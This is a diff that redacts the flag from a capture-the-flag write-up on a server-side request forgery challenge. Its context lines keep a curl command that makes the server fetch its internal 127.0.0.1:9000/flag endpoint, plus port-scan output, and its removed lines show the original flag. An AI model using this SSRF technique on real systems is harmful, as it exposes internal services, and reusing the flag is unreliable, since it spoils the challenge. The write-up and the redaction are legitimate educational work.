@@ -1,6 +1,6 @@
 # Internal Affairs — CTF Writeup
 
-> **Assumptions:** CHALLENGE CONTEXT was blank; these are my assumptions: a *Web / Server-Side Request Forgery (SSRF)* challenge on the CTF service at `http://54.72.82.22:8050`. Flag: `safctf{9f3a458f3a26e6372b5b5467e3e51edf}`. Tools used: browser, `curl`, DevTools. Dead end: trying public-facing URLs instead of internal `127.0.0.1` targets.
+> **Assumptions:** CHALLENGE CONTEXT was blank; these are my assumptions: a *Web / Server-Side Request Forgery (SSRF)* challenge on the CTF service at `http://54.72.82.22:8050`. Flag: `safctf{REDACTED}`. Tools used: browser, `curl`, DevTools. Dead end: trying public-facing URLs instead of internal `127.0.0.1` targets.
 
 ---
 
@@ -79,7 +79,7 @@ done
 
 ```
 --- port 9000 ---
-safctf{9f3a458f3a26e6372b5b5467e3e51edf}
+safctf{REDACTED}
 ```
 
 **What this tells you:** `http://127.0.0.1:9000/flag` is the internal flag endpoint, reachable only from the server itself.
@@ -135,7 +135,7 @@ done
 ```
 80 => 
 8080 => 
-9000 => safctf{9f3a458f3a26e6372b5b5467e3e51edf}
+9000 => safctf{REDACTED}
 ...
 ```
 
@@ -149,7 +149,7 @@ curl -sS "http://54.72.82.22:8050/fetch?url=http://127.0.0.1:9000/flag"
 ```
 Output:
 ```
-safctf{9f3a458f3a26e6372b5b5467e3e51edf}
+safctf{REDACTED}
 ```
 
 ### Burp Suite alternative
@@ -166,7 +166,7 @@ safctf{9f3a458f3a26e6372b5b5467e3e51edf}
 The flag came from the server **fetching an internal URL on its own loopback interface** and reflecting the response back:
 
 ```
-safctf{9f3a458f3a26e6372b5b5467e3e51edf}
+safctf{REDACTED}
 ```
 
 Retrieved with:
